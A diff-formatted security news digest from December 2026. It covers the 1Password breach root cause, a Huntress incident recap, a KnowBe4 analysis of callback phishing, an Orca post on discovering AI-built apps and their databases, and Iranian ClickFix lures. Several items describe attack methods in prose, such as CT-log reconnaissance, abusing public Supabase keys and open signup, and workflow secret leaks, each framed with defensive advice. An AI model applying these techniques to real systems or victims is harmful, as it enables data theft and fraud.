+1Password rolled back the compromised backend service and suspended the continuous delivery tool 24 minutes after the malicious version was deployed. However, the threat actor attempted to re-deploy their malicious code, and the company rotated the compromised credentials.
+
+“As responders revoked access, the threat actor pivoted from the GitHub OAuth token to the GitHub App private keys. The threat actor also tried to restore access, attempting to unsuspend one of the Apps eleven times in under two minutes,” the company says.
+
+Between November 20 and November 26, the threat actor made multiple attempts to re-establish access to the environment. Sign-in attempts to API endpoints and visits to the company’s blog included a user agent associated with OpenCode.
+
+In addition to these user agents, the attack speed, the attacker’s descriptive commit messages, the use of a single IP address, and repetitive attempts at failed routes suggest that the attack was AI-assisted, 1Password says.
+
+The company also notes that, while the threat actor did steal account records for a subset of its users, they did not access or download vault data. The data breach was limited to the company’s US environment, 1Password.com.
+
+The stolen customer data includes names, email addresses, SRP verifiers, and invitation and recovery tokens. The company notes that this data cannot be used to access user accounts or vault data and says it found no evidence that it has been used to compromise accounts.
+
+The security gaps
+
+The attack was possible because 1Password’s policies did not prevent devices from opening remote sessions on corporate laptops, the developer’s Linux device did not have the full security tooling stack, and the stolen GitHub CLI token could be used from any network.
+
+1Password’s tag protection rules also had a gap: pull requests require human approval during PR review, before the merge, but deployment workflows were not following the same gated path, allowing the attacker to create release tags pointing to unreviewed commits.
+
+Additionally, the company explains that tag and deployment protections were implemented at the repository level, and workflows running on any branch could access repository-level secrets. This allowed the attacker to modify a workflow to print secrets to the run log.
+
+To address these issues, 1Password now requires the full and mandated security tooling stack to run on Linux devices that can access sensitive resources. The company has updated its internal GitHub Enterprise Managed Users (EMU) organization and now restricts the creation, modification, or deletion of tags under the release/ prefix to approved release automation.
+
+### [1Password to ditch corporate Linux devices after bogus job interview led to breach](https://www.theregister.com/security/2026/12/18/1password-to-ditch-corporate-linux-devices-after-bogus-job-interview-led-to-breach/5317662)
+2026-12-18 · The Register Security · 1Password
+Evidence: press · single source · full text
+
+> The company's investigation indicates that the attacker used an existing SSH connection to move from the compromised personal computer to the developer's corporate Linux...
+
+1Password is retiring Linux computers from its internal device fleet after a developer's encounter with a bogus recruiter led to the theft of customer data and the password manager's private source code. The Canadian security biz, which disclosed the breach last month, published its root cause analysis and a technical breakdown of the intrusion on Thursday, revealing a series of security shortcomings that allowed the intruder to get as far as its production environment. The trouble began when a 1Password developer was approached on LinkedIn by a bogus recruiter purporting to be hiring for a backend engineering role at a major European fintech firm. On November 14, the developer ran a malicious coding exercise supplied by the recruiter on their personal computer. The company's investigation indicates that the attacker used an existing SSH connection to move from the compromised personal computer to the developer's corporate Linux machine, which lacked the full suite of mandatory security tools. Having pinched the developer's GitHub authentication token, the intruder began downloading private source code repositories on November 17. Two days later, they got their own code running in production. While 1Password required code changes to be reviewed before they could be merged, its release process allowed code to be tagged for deployment without going through those same checks. The attacker was also able to get their hands on repository-level secrets through workflows running on unreviewed branches. The malicious code was live for 24 minutes before 1Password rolled back the affected backend service. That was enough time for the intruder to make off with customer names, email addresses, account metadata, and tokens used in some account recovery and invitation emails. 1Password still hasn't put a figure on the number of customers affected, although it confirmed the stolen records came exclusively from its US environment. Its European and Canadian environments run on separate infrastructure. The company says its investigation found no evidence that encrypted password vaults were accessed or downloaded and that none of the stolen data, including the recovery tokens, is sufficient on its own to access customer accounts. Recovery and provisioning also require a separate confirmation code sent by email, 1Password says. It has increased those codes from six numeric digits to ten alphanumeric characters. Until its corporate Linux machines are retired, 1Password says they must run the full mandatory security tooling stack to access sensitive company resources. Inbound remote connections to corporate devices, previously prohibited by company policy, are now technically blocked. 1Password has also tightened its release controls and restricted access to publishing credentials. The use of bogus job interviews to compromise developers' machines is a well-worn tactic among North Korean hackers, notably those behind the Contagious Interview campaign, although 1Password has not publicly attributed the intrusion. The password manager says its own investigation is complete, but has enlisted CrowdStrike to independently verify its findings and the effectiveness of its remediation efforts. That work is ongoing. ®
+
+### [US State Department takes some systems offline following ‘potential security incident,’ internal memo shows](https://databreaches.net/2026/12/18/us-state-department-takes-some-systems-offline-following-potential-security-incident-internal-memo-shows/)
+2026-12-18 · Databreaches.net
+Evidence: press · single source · excerpt only
+
+> Raphael Satter and Humeyra Pamuk report: The US State Department has taken some of its systems offline following a “potential security incident,” according to an internal memo...
+
+Raphael Satter and Humeyra Pamuk report: The US State Department has taken some of its systems offline following a “potential security incident,” according to an internal memo seen by Reuters on Thursday. The State Department’s Cyber ‌Incident Response Team was investigating, the memo said, adding that the affected systems would remain deactivated “while investigation and...
+
+### [Amid Increasing Attacks, Small Businesses Need More Government Support](https://www.darkreading.com/cybersecurity-operations/increasing-attacks-small-businesses-government-support)
+2026-12-18 · Dark Reading
+Evidence: press · single source · no text
+
+### [Rapid Response Rewind: 2026 Incident Recap | Huntress](https://www.huntress.com/blog/2026-rapid-response-rewind)
+2026-12-18 · Huntress Blog · Huntress
+Evidence: first-party · single source · full text
+
+> This company-wide effort typically follows the following workflow: Identify the threat: Our Security Operations Center (SOC) flags a worrisome pattern internally or news spreads...
+
+When a zero day drops or a SOC analyst notices a widespread pattern of activity across multiple customers, Huntress stands up a "Rapid Response." This all-hands-on-deck effort pulls from every department in the company to ensure partners get protected, bugs get patched, and all of it gets communicated clearly. In 2026 we stood up Rapid Responses to several high-profile security incidents, including the axios npm supply chain compromise, php2shell, SCKit worm, and more.
+
+On the latest episode of Tradecraft Tuesday, Principal Threat Intelligence Incident Commander Andrew "Spike" Brandt and Senior Principal Security Researcher John Hammond revisited the year's most memorable incidents, shared lessons learned, and looked ahead to 2027.
+
+Note that this episode was recorded the day before we kicked off yet another Rapid Response, this one addressing the widespread NemesIIS vulnerability, which will be the topic of next month's episode. Stay tuned!
+
+Watch the full video below, and keep reading for clips and other highlights.
+
+What is a Rapid Response?
+
+"Rapid Response" is Huntress' name for the cross-functional coordination that kicks into gear when a major cyber incident affects a significant number of our partner environments.
+
+This company-wide effort typically follows the following workflow:
+
+Identify the threat: Our Security Operations Center (SOC) flags a worrisome pattern internally or news spreads publicly of a new vulnerability or exploit.
+
+Hunt and scope: Our Adversary Tactics and Detection Engineering and Threat Hunting (DE&TH) teams jump on the case, proactively investigating the scale of the impact and applying new detection strategies in real time.
+
+Detect and respond: Automated response triggers where activated, and our support team works directly with affected customers to ensure they are remediating effectively.
+
+Notify and publish: Along with mass customer communications, we often publish our findings and mitigation guidance to the Huntress blog, share technical details on social media, and serve as an authoritative source for media reporting.
+
+Apply lessons learned: When the dust settles, the team meets retroactively to discuss and implement product and process improvements.
+
+As Spike puts it, "It's Huntress's way of staying on top of the really problematic attacks that we're all subjected to. And this year has been a complete train wreck of Rapid Responses."
+
+Here are some of the more memorable incidents Huntress responded to in 2026:
+
+RMMs and mSP toolchains
+
+In the following incidents, attackers abused remote management and monitoring (RMM) software and other tools used by managed service providers (MSPs) to pivot to many downstream environments. The people and platforms that hold administrative access are high-value targets, and a response can resume after the initial event appears quiet.
+
+Bomgar: Exploitation returned in a later incident, with broad containment across organizations under one MSP.
+
+N-central: Attackers abused a vendor support account; subsequent investigation led to Huntress-credited CVEs.
+
+ScreenConnect VBS worm: Rogue clients spread scripts to technicians; a related critical vulnerability later enabled further technician-focused activity.
+
+Able2Shell: A public release of N-central exploit code prompted a cloud-service shutdown, rapid communications, and a large hotfix.
+
+SCKit: A ScreenConnect worm spread quickly across organizations by targeting technician access.
+
+Spike shed light on which RMM tools we see abused most often, and how we work with their vendors when disclosing new campaigns:
+
+Edge and server bugs
+
+Throughout 2026, internet-facing servers and appliances remained a recurring exposure; a patch did not always end the incident.
+
+SolarWinds Web Help Desk: Attackers repurposed defender tooling and infrastructure during an intrusion.
+
+SonicWall SMA: Separate actor groups exploited the appliance in the same period.
+
+PaperCut: An urgent vendor advisory led to rapid investigation, exploitation findings, and discovery of an emergency-patch bypass.
+
+AhsayCBS: Exploitation affected partner environments; a proof of concept also worked against a build believed to be patched, leading to corrected guidance and further investigation.
+
+php2shell: Though we ultimately did not observe exploitation, leaked vulnerability details and a flood of questionable proof-of-concept claims required fast validation and careful communication before patch availability.
+
+Revisiting php2shell prompted John and Spike to discuss how AI is complicating every phase of vulnerability disclosure, from initial discovery to slop proofs-of-concept posted to social media:
+
+Identity at scale
+
+We observed attackers abuse tokens, passwords, and trusted application credentials without relying on a conventional software exploit.
+
+Railway campaign: Device-code phishing affected hundreds of organizations.
+
+FortiBleed: An exposed credential collection was matched against partner telemetry.
+
+LSHIY password spray: Legacy authentication flows bypassed expected MFA protections at scale, prompting detections and infrastructure disruption.
+
+SkyKick/ConnectWise app credential: A stolen application credential enabled access across multiple tenants; the app was disabled in affected environments.
+
+John highlighted how our Rapid Response to the Railway device code phishing campaign directly led to the creation of our new Adversary Infrastructure capability in our Identity Threat Detection and Response (ITDR) product.
+
+Supply chain and vendors
+
+Trusted third parties can create exposure even when an organization's own controls are in place, as we saw in the following incidents:
+
+Axios npm compromise: A maintainer account compromise led to malicious package releases and rapid in-the-wild activity.
+
+Canvas/Instructure breach: A cloud service-provider incident affected educational institutions.
+
+Klue breach: A forgotten integration credential exposed multiple victims, including Huntress.
+
+Spike elaborated on how he communicates directly with compromised third-party vendors as part of his role as Incident Commander:
+
+Lessons from 2026
+
+Some high-level takeaways from this wild year of Rapid Responses:
+
+A vendor patch may not be the end of the investigation.
+
+Incidents can arrive on holidays, weekends, and outside normal working hours.
+
+Not every response needs a blog or a full-scale response; We use the term "RR-lite" for less widespread incidents that still require focused coordination.
+
+Strong rapid responses can produce product improvements.
+
+Looking ahead to 2027
+
+To wrap things up, Spike and John shared their predictions for what we'll see in 2027:
+
+AI-assisted intrusions will become even more visible and high-volume.
+
+The MSP toolchain is expected to remain a prime target.
+
+Identity attacks will continue to exploit legacy flows and trusted applications.
+
+Expect continued vulnerability research and both responsible and irresponsible disclosures.
+
+Like what you just read? Join us every month for Tradecraft Tuesday—our live webinar where we expose hacker techniques and talk nerdy with live demos. Snag your spot now!
+
+### [Woolworths cyberattack: online shopping shut until 2027 after A$180 million sales hit](https://databreaches.net/2026/12/18/woolworths-cyberattack-online-shopping-shut-until-2027-after-a180-million-sales-hit/)
+2026-12-18 · Databreaches.net
+Evidence: press · 2 sources · excerpt only
+
+> The supermarket group has confirmed its online shopping services will not be restored until the new year, after two cyberattacks in December forced it to take websites and apps...
+
+mltzm reports: Woolworths customers in Australia and New Zealand will do their Christmas shopping in physical stores this year. The supermarket group has confirmed its online shopping services will not be restored until the new year, after two cyberattacks in December forced it to take websites and apps offline and disrupted the systems that pick,...
+
+### [TOAD Attacks: How Callback Phishing Weaponizes The Phone Number](https://blog.knowbe4.com/toad-attacks-callback-phishing-phone-number)
+2026-12-18 · KnowBe4 Blog
+Evidence: first-party · single source · full text
+
+> Instead of delivering malware or harvesting credentials in the inbox, the attacker carries out the real compromise over the phone
+
+Lead Analysts: Gavin Thomson, James Dyer
+
+An email lands in an inbox. It is malicious, yet it carries none of the usual signs of an attack. There is no malware attachment, no phishing link, and no credential-harvesting form. Its only job is to transition the recipient from email to a live phone call.
+
+This technique is known as callback phishing, or telephone-oriented attack delivery (TOAD). It has quickly become one of the most effective ways for attackers to get past traditional email defenses. KnowBe4 Threat Labs has tracked a sharp rise in this activity, with TOAD increasing by 329% in November 2026. In this blog, we look at how TOAD campaigns unfold, from the email lure to the phone call, and where the phone numbers lead.
+
+Key Findings
+
+TOAD activity has seen a sharp increase. In November 2026, TOAD attacks increased by 329% compared to the previous month.
+
+Most numbers lead to North America. More than nine in 10 phone numbers in TOAD emails used the +1 country code shared by the U.S. and Canada.
+
+Real Gmail accounts. Nearly eight in 10 TOAD emails (78%) were sent from genuine Gmail accounts.
+
+PayPal is the brand of choice. The image-based PayPal receipt campaign shown below made up nearly four in five of the TOAD emails we analyzed. Where a brand appeared in the subject line or sender name, PayPal still led (43%), followed by Amazon (35%), Apple (9%), McAfee (6%) and Geek Squad (5%).
+
+The goal is a conversation, not a click. Once the victim is on the phone, attackers push for remote access, credentials and MFA codes, or a direct payment.
+
+What Is a Callback Phishing (TOAD) Attack?
+
+TOAD is a hybrid phishing technique where the email acts purely as bait to get the target onto a live phone call with an attacker. Instead of delivering malware or harvesting credentials in the inbox, the attacker carries out the real compromise over the phone.
+
+This shift makes TOAD uniquely difficult to stop. Traditional Secure Email Gateways (SEGs) rely heavily on scanning links, attachments, and known malicious domains. An email containing only a phone number and social engineering lures gives them very little to inspect, so it often passes through security defenses untouched.
+
+"By moving the interaction off the corporate network and onto a voice call, attackers strip away technical security controls and rely entirely on real-time psychological manipulation."- Gavin Thomson, Jr. Cybersecurity Threat Researcher
+
+A typical TOAD campaign unfolds in two distinct phases: the email lure and the voice call.
+
+Phase 1: The Email
+
+The email has one goal: to create enough urgency, curiosity, or panic that the recipient dials the number. Attackers design these messages to slip past spam filters and provoke an immediate reaction. The lures vary widely, but the aim is always to move the attack out of the inbox and onto the phone.
+
+Example 1: The Fabricated Invoice
+
+A fake PayPal receipt borrows the appearance of a familiar payment service. Branding, a transaction ID, and an itemized charge help the message resemble an ordinary purchase confirmation. The supposed payment creates concern, and a prominent support number offers an immediate fix.
+
+This lure was not a one-off. It was the largest TOAD campaign we tracked, making up 78% of all TOAD in November. It was also polymorphic, constantly changing its Gmail account, display name and subject line. More than 9,000 different Gmail accounts sent the campaign in November, and two in three of them sent just one email. The emails contained no link and no attachment, and almost no text beyond the image itself.
+
+Every detail is designed to create urgency. The message reports a payment the recipient never made, to an unfamiliar crypto business called "BTC Trade Desk LLC." The receipt then lists the next payment of the same amount as due "Next Week same day," so the charge appears to repeat until someone stops it. The only way offered to stop it is to "contact the Service Team." The same number appears again in the footer as "PayPal Customer Service," making it feel genuine and presenting it as the official route.
+
+Why does it work? The financial shock overrides critical thinking. Rather than checking their PayPal account or calling their bank, the recipient calls the "cancellation" number to stop the charge before it happens again.
+
+What the attacker wants. A phone call. The email asks for nothing else, which is why it gives a filter so little to catch.
+
+In this campaign, the attackers embedded the fake receipt as an image inside the HTML of the email. That means the phone number is not in the message text at all, making it increasingly challenging for security solutions to identify and flag the attack. Even a filter that can read the image faces a second problem. Plenty of legitimate emails contain phone numbers, so a number alone is not enough to flag a message.
+
+Delivery formats vary, from attached PDFs to lures impersonating other household names like Amazon or Geek Squad. But most TOAD emails carried no attachment at all. The image-only lure, with no link and no attachment, made up 78% of November's TOAD. The exact mechanism matters less than the result. What matters is creating enough panic to get the victim on the phone.
+
+Example 2: Legitimate Service Abuse
+
+Not every TOAD lure needs a spoofed email. Attackers also get trusted cloud platforms, such as Microsoft, AWS, Google, and DocuSign, to deliver the lure for them.
+
+Some campaigns use these services simply to host the lure, such as a fake invoice stored on a trusted file-sharing site. Others go further and abuse how the platforms themselves work.In these campaigns, attackers create legitimate accounts and type fake billing warnings and phone numbers into fields the platform lets users customize, such as a document title, sender name or meeting invite. When the platform generates its automated notification, it copies that text into a genuine email and sends it from its own servers.
+
+The Slack invitation above highlights the sophistication of this attack. The malicious actor set their Slack display name to "Google Payment Completed" and named their workspace "Payment Charged $549. Not You? Call", followed by their phone number. When they invited the target, Slack placed both fields into its standard template and sent a genuine email from a real slack[.]com address. There is no spoofed sender or lookalike domain to spot, and the phone number sits in the subject line, visible before the email is even opened. The hook is the same as in Example 1: an unexpected charge, and a number to call to stop it.
+
+Because messages like this are generated by the platform itself, they carry the platform's valid DKIM signature and pass DMARC for a highly trusted domain. About one in eight of the TOAD emails analyzed were generated by a legitimate platform this way, including Microsoft, AWS, and Claude. Both security filters and recipients see a legitimate notification from a brand they recognize. This can help the email bypass security tools and lower the recipient's guard, making them far more likely to dial the number without a second thought.
+
+Phase 2: The Phone Call
+
+Once the victim dials the number, the attacker transitions from automated delivery to live social engineering. Because the victim initiated the call themselves, they inherently place more trust in the person on the other end of the line. Attackers exploit that psychological bias to steer the conversation and push their malicious objectives.
+
+Where Do the Phone Numbers Lead?
+
+The phone number is the one element every TOAD email must contain. It is the attacker’s real payload.
+
+"More than 9 in 10 phone numbers extracted used the +1 country code shared by the U.S. and Canada."- Gavin Thomson, Jr. Cybersecurity Threat Researcher
+
+A North American number does not mean a North American caller. Attackers can rent virtual numbers in many countries within minutes, forward the calls anywhere and drop the numbers once a campaign is reported. A +1 number also fits the U.S. brands most often impersonated, and it looks like an ordinary customer service line, even to recipients outside North America.
+
+What Happens on the Call
+
+The caller typically “confirms” the charge, then offers to help cancel or refund it. From there, the most common objectives are:
+
+Remote Access: The attacker convinces the victim to download legitimate remote monitoring and management (RMM) software, such as AnyDesk, TeamViewer, or ScreenConnect, under the guise of processing a refund or fixing an issue. Once connected, the attacker can deploy malware, steal sensitive files, or move laterally across a corporate network.
+
+Money: The attacker collects card details, talks the victim into a bank transfer, or runs a fake refund scam. In a refund scam, the victim is told they were refunded too much and asked to send back the "difference.”
+
+Credentials or MFA codes: Posing as IT support or a fraud department representative, the attacker tricks the victim into reading out account passwords or one-time Multi-Factor Authentication (MFA) codes in real time, allowing them to bypass login protections immediately.
+
+How Can You Protect Against TOAD Attacks?
+
+TOAD attacks succeed in the gap between the inbox and the phone. Closing that gap comes down to a few simple habits anyone can follow:
+
+Don't use the number in the email. If a charge looks wrong, sign in to the account directly, or call the number on the company's official website.
+
+Treat surprise charges as a red flag, not an emergency. The pressure to act right now is part of the attack.
+
+Never let a caller install software on your device. A genuine refund does not require remote access to your computer.
+
+Never read out a password or MFA code. Real IT and fraud teams will not ask for them over the phone.
+
+Remember that "authenticated" doesn't mean "safe." A real DocuSign or Google notification can still carry an attacker's words.
+
+Hang up and report. If a call feels wrong, end it, then report the email to your IT or security team.
+
+Where KnowBe4 Can Help
+
+TOAD campaigns rely on trust in a familiar brand and a charge notice that looks routine. At a technical level, little in these emails looks malicious. There is no attachment to detonate, no link to scan, and no credential form. The real compromise happens on a live phone call outside the inbox. That is the layer where KnowBe4 Inbound Threat Detection & Response is designed to help.
+
+KnowBe4 Inbound Threat Detection & Response: Real-time behavioral AI
+
+Traditional email defenses lean on links, attachments, and known malicious domains, and TOAD gives them very little of any. In the PayPal example, the receipt is an image, so the phone number is not in the message text at all. About one in eight of the TOAD emails we analyzed were generated by a legitimate platform. Those messages carry a valid DKIM signature and pass DMARC for a trusted domain, so authentication alone says little about intent.
+
+KnowBe4 Inbound Threat Detection & Response uses behavioral AI and natural language processing to analyze inbound mail-flow patterns for social engineering signals. These include urgency, mismatched context, and a message that does not fit how a sender normally behaves. It does not depend on file signatures or known-bad domains. A Slack invitation whose workspace name warns of a $549 charge and asks the reader to call is a clear mismatch between a routine notification and its content. That mismatch is the kind of signal the behavioral analysis can help surface.
+
+Context-aware warning banners
+
+In a TOAD attack, the decisive moment is the call, not the click. Context-aware warning banners, part of Inbound Threat Detection & Response, add an alert directly into the email. In TOAD attacks, a banner flagging these messages would help the user take a second look and ideally stop the attack flow in its tracks.
+
+The recipient may see it before reaching for the phone, at the point where the fake charge creates panic and the supplied number looks like the fix.
+
+Remediation & Response
+
+Detection is one layer. The other is people who notice something is wrong and say so. KnowBe4 Remediation & Response gives users a way to report suspicious emails and gives security teams a single place to review those reports. Global Blocklist, Global PhishRIP, and automatic quarantine can help teams respond to reported emails. That matters here because TOAD activity rose 329% in November 2026, and the same lure may reach many inboxes at once.
+
+Security Awareness Training
+
+Several of the habits that blunt TOAD are things users can learn. They include treating a surprise charge as a red flag, ignoring the number in the email and signing in to the account directly instead. KnowBe4 Security Awareness Training uses recurring simulated phishing and training to help users recognize urgent requests and unfamiliar contact details over time.
+
+### [How an attacker finds your organization’s vibe-coded apps before you do](https://orca.security/resources/blog/how-an-attacker-finds-your-organizations-vibe-coded-apps-before-you-do/)
+2026-12-18 · Orca Security Blog · Orca Security
+Evidence: first-party · single source · full text
+
+> An application discovered without its data store tells you almost nothing about your exposure, because the database is the thing an attacker is actually after
+
+Executive Summary: How attackers find vibe-coded apps through public certificate logs
+
+Vibe-coded apps are applications built by describing what you want to an AI app builder rather than writing code. These apps now ship from teams that have never filed a security review. For security teams, imagine someone in your organization built an application with an AI app builder and put it on one of your domains. You have no record of it. An attacker does not need one either, because the internet publishes the hostname for them.
+
+Every publicly trusted certificate is written to Certificate Transparency logs, by design, within seconds of being issued. That includes the certificate for the app your marketing team generated, for example. From there, working out which of those hostnames are AI-built applications is cheap enough that the Orca Research Pod built it and ran it continuously across four platforms.
+
+The uncomfortable part is the asymmetry vibe coding creates:
+
+You need your whole inventory. An incomplete list of AI-built apps in your estate is a list that misses the one that matters.
+
+An attacker needs one. Incomplete coverage costs them nothing, because they are not doing inventory. They are shopping.
+
+Every limitation we hit in this research, and there are several real ones, hurts the defender and leaves the attacker unaffected. That is the finding, and it is the honest argument for looking from inside your own estate rather than from outside it.
+
+To be clear about what we are claiming: we built the capability and measured it. We are not saying we observed anyone doing this. We are saying it costs almost nothing to build, so the absence of evidence should not be much comfort.
+
+How attackers build a target list from certificate transparency logs
+
+Step 1: Watch Certificate Transparency Logs
+
+Every certificate issued by a public CA is logged and the logs are streamable. You do not scan for these applications. You wait, and the hostnames arrive as they are created. A new app on a custom domain announces itself the moment its certificate is issued.
+
+Step 2: Filter hostnames with a cheap DNS gate
+
+CT emits an enormous volume of hostnames, and probing every one of them means a TLS handshake and a full page fetch each. That does not scale. So before spending anything, ask a much cheaper question: could this host even be one of these platforms? Each of these platforms serves custom domains from identifiable address space, or behind identifiable CNAME targets, so the question is answerable with a single UDP packet.
+
+That gate is the entire trick. It turns an unaffordable problem into an affordable one, and it is available to anyone with a small server and a local resolver.
+
+Step 3: fingerprint the AI app builder from the served page
+
+Whatever survives the gate gets fetched, and the page itself says who built it. A generator meta tag. A badge script, in one case carrying a per-project identifier as a parameter. A default social-preview image nobody replaced. An og:url still pointing at the builder’s own domain because it was never repointed at the custom domain.
+
+None of that is a vulnerability. It is all public information, served to anyone who asks for the page.
+
+From hostname to database: why the Supabase key in the browser matters
+
+A list of hostnames is not worth much on its own. What makes it worth building is that the next step is usually free.
+
+These applications ship their database credentials to the browser, and that is not a mistake. Supabase’s model is explicit about it: the publishable key, formerly the anon key, identifies the project and is meant to be public. It is safe on its own, because row-level security policies inside Postgres are what actually decide who may read which rows. So the frontend bundle of a generated app legitimately contains the project reference and a working key.
+
+Which means discovery does not end at a hostname. Fetch the page, read the bundle, and you have the address of the database and a credential to knock with. We proved that chain end to end against an application we built ourselves on one of these platforms, starting from nothing but its public URL.
+
+Whether the knock is answered is entirely down to configuration.
+
+Where row-level security is properly configured, the key is exactly as harmless as the documentation says. Where it is not, the same request returns rows. Part 4 of this series will measure what these generators actually produce, and close to half of the generated backend functions we surveyed hold an administrative service_role key with no authorization logic in them at all. That key bypasses row-level security entirely.
+
+There is also an escalation path that needs no vulnerability of any kind. Most of the platform-native databases we sampled had open signup with email auto-confirm enabled. An attacker holding the public key registers an account, has it confirmed automatically, and comes back holding the authenticated role rather than the anonymous one. Policies written to keep strangers out routinely grant everything to any logged-in user, because that is the role the app’s own customers hold.
+
+Why write access to an app’s database is worse than read access
+
+Read access gets the attention, because a data breach is easy to picture. Write access is worse and comes from the same misconfiguration, since a policy set is a per-operation thing and insert or update is frequently left open even where select was considered.
+
+Once an attacker can write rows, they are no longer reading your data. They are supplying it.
+
+Any table whose contents the application renders becomes a stored cross-site scripting sink. Write a row containing script, and the app serves it to every user who opens that view, including an administrator. At that point the exposure is not a database read, it is script execution in an authenticated session inside your own application, and the reach is whatever that session can do.
+
+The same primitive covers a lot of ground beyond that. Content on a public page can be defaced. Payment or contact details rendered from a table can be replaced with the attacker’s. Where the application has an AI feature reading from those tables, and on these platforms it very often does, written rows become prompt injection into the app’s own model calls.
+
+None of this requires a platform defect. It is one misconfigured policy set, reached with a key the application published itself.
+
+Research scope: what we tested and what we did not
+
+Everything above was proven against applications we built and own. We also identified live third-party applications carrying this pattern from public source and metadata alone, one of them handling patient data, and we sent no request to any of their databases. Their existence is the point: the chain from a certificate log entry to someone else’s data is short, cheap, and requires no privileged position anywhere.
+
+Separating ‘built by’ from ‘hosted on’ in AI app discovery
+
+Here is where this kind of research usually goes wrong, and the correction is worth more than the method.
+
+There are two entirely separate claims you can make about a hostname:
+
+Claim | What it means | Evidence
+
+Generated by a builder | the app was built by this platform | page content
+
+Running on a platform | this is where it is hosted | DNS, response headers
+
+They are not the same claim and one does not imply the other. We measured how weakly: across our own customer fleet, one platform’s hosting evidence appeared in hundreds of organizations while any tell of its AI builder appeared in a couple. Hosting implied the builder in roughly one percent of cases.
+
+So we store them in separate columns by construction, and hosting can never promote a row to an AI-built verdict. When the gate proves a platform is running something but nothing in the page proves the platform built it, the row is stored as hosting only, with the builder field left empty. That is the honest result.
+
+If you take one thing from this post as a practitioner, take that. Conflating those two columns is how a discovery dataset ends up confidently wrong.
+
+Why grepping response headers for builder names gives the wrong answer
+
+The obvious cheap approach is to grep response headers for builder names. No page fetch, no parsing, and header data is often already retained.
+
+Measured across our fleet, every single match was a Content Security Policy frame-ancestors entry. Every one. That header means the site permits itself to be embedded inside the builder’s interface, which is very nearly the reverse of what you were trying to establish. You get a list of companies that integrated with a builder, not companies that built something with one.
+
+We retired two header-based methods over this. Both proved hosting rather than authorship.
+
+What we got wrong about fingerprinting one AI app builder
+
+An earlier version of this research concluded that one of the four platforms could not be attributed from a served page at all. We were wrong.
+
+The mistake was reading the wrong artifact. We inspected index.html in two of that builder’s repositories, found a stock framework shell with nothing identifying, and concluded there was nothing to fingerprint. But that builder’s deploy pipeline injects a badge into the deployed page. The repository understates what actually ships.
+
+Checked properly, against several hundred live custom domains from our own corpus, ten carried a builder reference, and not one of them was a CSP frame-ancestors entry. Every single one was a genuine authorship artifact.
+
+Two lessons, and the second is the useful one. Inspect the artifact that reaches the browser, not the one in the repository. And be suspicious of your own negative results: “we could not find a fingerprint” is a claim about your method at least as much as about the target.
+
+Limits of external discovery, and why they only hurt defenders
+
+Now the limitations, which matter because of who they inconvenience.
+
+Anything behind a general-purpose CDN disappears. A site proxied through a CDN resolves to the CDN, so the DNS gate never sees the platform and the probe never happens. There is no cheap fix.
+
+Applications on the platform’s own domain never appear in CT at all. Every one of these platforms serves its native zone behind a wildcard certificate, so individual native subdomains are never logged. If your team never attached a custom domain, this entire method is blind to their app.
+
+Apps are not reliably hosted by the builder that made them. One application we studied runs on an unrelated hosting provider with nothing in its repository referencing that provider at all. The only trace is a deployment URL written into a repository metadata field. Any fingerprinting keyed on the builder’s own domain misses these completely.
+
+Some applications carry no marker. The gate proves a platform is running the app and the page proves nothing about who wrote it, so the honest verdict is hosting only.
+
+Read that list as a defender and it is disqualifying. You cannot build an asset inventory on a method that is blind to every app without a custom domain, every app behind a CDN, and every app whose marker was edited out.
+
+Read the same list as an attacker and none of it matters. They were never trying to enumerate your estate. They needed one exposed application, and the method that found some of your fleet found enough.
+
+How to secure vibe-coded apps and the databases behind them
+
+Assume the external list already exists. Your certificates are public and there is nothing to opt out of. Treat any AI-built app on a custom domain as discoverable.
+
+Do not use external discovery as your inventory. It is structurally incomplete in ways that are invisible from the outside, and the gaps are not random.
+
+Look from the inside instead. Package inventory, commit metadata, build artifacts and the cloud identities a builder provisions in your own account are all signals only you have. That is the subject of the previous post in this series.
+
+Pair every app with its database. An application discovered without its data store tells you almost nothing about your exposure, because the database is the thing an attacker is actually after.
+
+Assume the database key is already public. It ships in the browser bundle by design, so row-level security is not defence in depth. It is the only boundary there is, and it needs verifying per table rather than per project.
+
+Check your write policies, not just your read policies. Insert and update are separate operations, and are commonly left open on tables where select was locked down.
+
+Audit existing rows for injected content. If write access has been open, the payload is already in your database, and reading your policy settings will not surface it.
+
+Turn off open signup and email auto-confirm unless you genuinely need self-service registration. Together they hand an attacker the authenticated role for free.
+
+Watch your own CT logs. The same feed an attacker would use is an early warning system for you: a certificate on a hostname nobody filed a ticket for is worth a question.
+
+How Orca helps
+
+The research above comes down to one point: discovery from outside your estate finds some of your AI-built apps, and an attacker only needs one. The complete picture only exists from the inside.
+
+Orca AI AppGen Security extends the agentless discovery that already covers your cloud estate to the apps your teams build with tools like Claude, Replit, Lovable, Vercel and Bolt. Nobody has to report the app, attach a custom domain or point a scanner at a repository. Orca finds it, flags default misconfigurations such as public URLs and missing authentication, and then answers the question this post kept returning to: what is the app connected to?
+
+Findings land in the same risk model as the rest of your cloud, with no new console. An exposed app is weighed against the sensitive data it touches and the overly permissive cloud identities it runs under, so your team sees which AI-built app is one step from a breach, not just a longer inventory. It is part of a unified cloud security platform that covers cloud, code and AI in one place.
+
+### [Suspected Iranian Hackers Use Fake Atlantic Council and CBS News Sites to Deliver Backdoors](https://thehackernews.com/2026/12/suspected-iranian-hackers-use-fake.html)
+2026-12-18 · The Hacker News
+Evidence: press · single source · full text
+
+> NET Native AOT for malware tooling was highlighted by Check Point back in July in connection with an Iranian threat cluster dubbed Cavern Manticore
+
+A suspected Iranian cyber espionage campaign has leveraged fake Atlantic Council and CBS News pages to host macOS and Windows backdoors, according to new findings from Iru.
+
+It's assessed that the goal of the campaign is to target think-tank fellows, former officials, and outside experts. First signs of the activity were recorded in July 2026.
+
+"The July and December infrastructure point to the same audience: each lure and command-and-control (C2) domain names a policy institution, a news outlet, or politics, while the download name RandApp borrows the RAND Corporation's name," Iru security researcher Cristian Molina said.
+
+"Both lures mimic the meeting and guest-booking routines these experts follow in their work—routines that documented espionage campaigns have exploited since 2021."
+
+The lookalike Atlantic Council portal ("meet.atlanticcouncil[.]co") is designed to serve a bogus Cloudflare verification check that employs a ClickFix-style lure, instructing Mac visitors to paste a command into Terminal that downloads RandApp, which then serves as a conduit for a backdoor called DotNetAgent.
+
+The backdoor, built with .NET Native AOT, is installed as a LaunchAgent masquerading as an update checker and periodically contacts an external server for shell, download, and upload tasks. The use of .NET Native AOT for malware tooling was highlighted by Check Point back in July in connection with an Iranian threat cluster dubbed Cavern Manticore.
+
